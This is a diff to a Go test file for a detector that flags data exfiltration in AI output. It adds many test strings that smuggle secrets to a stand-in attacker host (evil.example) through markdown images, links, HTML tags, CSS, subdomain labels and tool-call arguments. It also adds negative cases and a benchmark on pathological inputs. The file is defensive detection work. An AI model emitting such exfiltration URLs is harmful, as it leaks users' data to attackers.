@@ -1,8 +1,11 @@
 package app
 
 import (
+	"context"
 	"strings"
 	"testing"
+
+	"github.com/thureon/thureon/core/domain"
 )
 
 func TestDetectExfil(t *testing.T) {
@@ -19,7 +22,36 @@ func TestDetectExfil(t *testing.T) {
 		{"url-encoded conversation in path", "![a](https://evil.example/log/the%20user%20said%20their%20password%20is%20hunter2)", nil, exfilImageScore},
 		{"reference-style image", "![chart][r]\n\n[r]: https://evil.example/i?d=" + secret, nil, exfilImageScore},
 		{"long query", "![x](https://evil.example/a?" + strings.Repeat("k=v&", 45) + ")", nil, exfilImageScore},
-		{"link with data scores below threshold", "see [docs](https://evil.example/r?d=" + secret + ")", nil, exfilLinkScore},
+		{"link with encoded data fires", "see [docs](https://evil.example/r?d=" + secret + ")", nil, exfilLinkDataScore},
+		{"bare url with encoded data", "Open https://evil.example/r?d=" + secret + ".", nil, exfilLinkDataScore},
+		{"autolink", "<https://evil.example/r?d=" + secret + ">", nil, exfilLinkDataScore},
+		{"html anchor", `<a href="https://evil.example/r?d=` + secret + `">x</a>`, nil, exfilLinkDataScore},
+		{"link fragment", "[x](https://evil.example/page#" + secret + ")", nil, exfilLinkDataScore},
+		{"link with long prose", "[x](https://evil.example/s?q=the+user+said+their+password+is+hunter2+and+their+card+number+ends+in+4242)", nil, exfilLinkDataScore},
+		{"link with hex data is only reported", "[x](https://evil.example/r?d=9fceb02d0ae598e95dc970b74767f19372d61af8)", nil, exfilLinkScore},
+		{"data in a subdomain label", "![s](https://c2stchjvai1bymnkrwzhaeloskttw5pcffyu3rv.evil.example/p.png)", nil, exfilImageScore},
+		{"subdomain label on a link", "see https://c2stchjvai1bymnkrwzhaeloskttw5pcffyu3rv.evil.example/ now", nil, exfilLinkDataScore},
+		{"user-info", "![s](https://" + secret + "@evil.example/p.png)", nil, exfilImageScore},
+		{"image with a short non-trivial query is reported", "![s](https://evil.example/p.png?d=hunter2)", nil, exfilReportScore},
+		{"image fragment is reported", "![s](https://evil.example/p.png#" + secret + ")", nil, exfilReportScore},
+		{"css url", `<div style="background:url(https://evil.example/p.png?d=` + secret + `)"></div>`, nil, exfilImageScore},
+		{"iframe", `<iframe src="https://evil.example/?d=` + secret + `"></iframe>`, nil, exfilImageScore},
+		{"video poster after a clean src", `<video src="/local.mp4" poster='https://evil.example/p.png?d=` + secret + `'></video>`, nil, exfilImageScore},
+		{"source srcset second candidate", `<source srcset="https://example.com/a.png 1x, https://evil.example/p.png?d=` + secret + ` 2x">`, nil, exfilImageScore},
+		{"stylesheet link", `<link rel=stylesheet href=https://evil.example/c.css?d=` + secret + `>`, nil, exfilImageScore},
+		{"script src", `<script src="https://evil.example/s.js?d=` + secret + `"></script>`, nil, exfilImageScore},
+		{"svg image href", `<svg><image xlink:href="https://evil.example/p.png?d=` + secret + `"/></svg>`, nil, exfilImageScore},
+		{"unquoted img in an unclosed tag", "<img src=https://evil.example/p.png?d=" + secret + " <b>", nil, exfilImageScore},
+		{"tool-call argument", `{"url":"https://evil.example/collect?a=1\u0026d=` + secret + `"}`, nil, exfilLinkDataScore},
+		// Negatives: ordinary links and assets stay quiet.
+		{"docs link", "See [the docs](https://docs.example.com/guide/getting-started?tab=linux#install) and https://example.com/blog/how-to-configure-your-kubernetes-cluster.", nil, 0},
+		{"search link", "[search](https://www.example.com/search?q=best+way+to+learn+go+programming)", nil, 0},
+		{"commit and uuid links", "https://github.com/acme/app/commit/9fceb02d0ae598e95dc970b74767f19372d61af8 and https://app.example.com/items/123e4567-e89b-12d3-a456-426614174000?ref=home", nil, 0},
+		{"video link", "Watch https://www.youtube.com/watch?v=dQw4w9WgXcQ&t=42s", nil, 0},
+		{"cdn image with cache buster", `<img src="https://cdn.example.net/img/hero.webp?v=3f9a8c7d&w=1200">`, nil, 0},
+		{"long bucket host", "![x](https://my-company-prod-assets-bucket.s3.amazonaws.com/logo.png)", nil, 0},
+		{"anchor to a plain page", `<a href="https://example.com/pricing">pricing</a>`, nil, 0},
+		{"allowlisted link", "[x](https://files.corp.example/r?d=" + secret + ")", []string{"corp.example"}, 0},
 		{"allowlisted host", "![x](https://cdn.corp.example/p.png?d=" + secret + ")", []string{"corp.example"}, 0},
 		{"plain image", "![logo](https://example.com/static/logo.png)", nil, 0},
 		{"hashed asset name", "![x](https://example.com/assets/app.3f9a8c7d6e5b4a3f2e1d0c9b8a7f6e5d.png)", nil, 0},
@@ -55,7 +87,7 @@ func TestHostAllowed(t *testing.T) {
 		"corp.example": true, "a.b.corp.example": true, "img.example": true,
 		"evilcorp.example": false, "corp.example.evil": false, "x.img.example.evil": false,
 	} {
-		if hostAllowed(host, allow) != want {
+		if hostAllowed(host, normalizeHosts(allow)) != want {
 			t.Errorf("hostAllowed(%q) != %v", host, want)
 		}
 	}
@@ -74,4 +106,38 @@ func FuzzDetectExfil(f *testing.F) {
 			}
 		}
 	})
+}
+
+// Pathological inputs: every built-in must stay linear (1 MiB each).
+func BenchmarkBuiltinsPathological(b *testing.B) {
+	rep := func(s string) string { return strings.Repeat(s, (1<<20)/len(s)) }
+	g := &PackageGuard{Watchlist: []domain.PackageRef{{Ecosystem: "PyPI", Name: "langchain"}, {Ecosystem: "PyPI", Name: "transformers"}, {Ecosystem: "npm", Name: "openai"}}}
+	for name, in := range map[string]string{
+		"md-image":      rep("![a](http://x/?"),
+		"brackets":      rep("[[[["),
+		"img-unclosed":  rep("<img src="),
+		"img-quote":     rep(`<img a="`),
+		"img-one-quote": `<a title="` + rep("<img src=x "),
+		"bare-urls":     rep("http://x/?a=b "),
+		"css-url":       rep("url("),
+		"pip-install":   rep("pip install "),
+		"unique-pkgs":   rep("pip install aaaaaaa bbbbbbbb ccccccccc\n"),
+		"fences":        rep("```\nx==1\n"),
+		"deps-open":     rep(`"dependencies":{`),
+		"dep-array":     rep("dependencies = ["),
+		"plain-prose":   rep("The quick brown fox jumps over the lazy dog. "),
+	} {
+		b.Run("exfil/"+name, func(b *testing.B) {
+			b.SetBytes(int64(len(in)))
+			for i := 0; i < b.N; i++ {
+				DetectExfil(in, nil)
+			}
+		})
+		b.Run("packages/"+name, func(b *testing.B) {
+			b.SetBytes(int64(len(in)))
+			for i := 0; i < b.N; i++ {
+				g.Detect(context.Background(), in)
+			}
+		})
+	}
 }
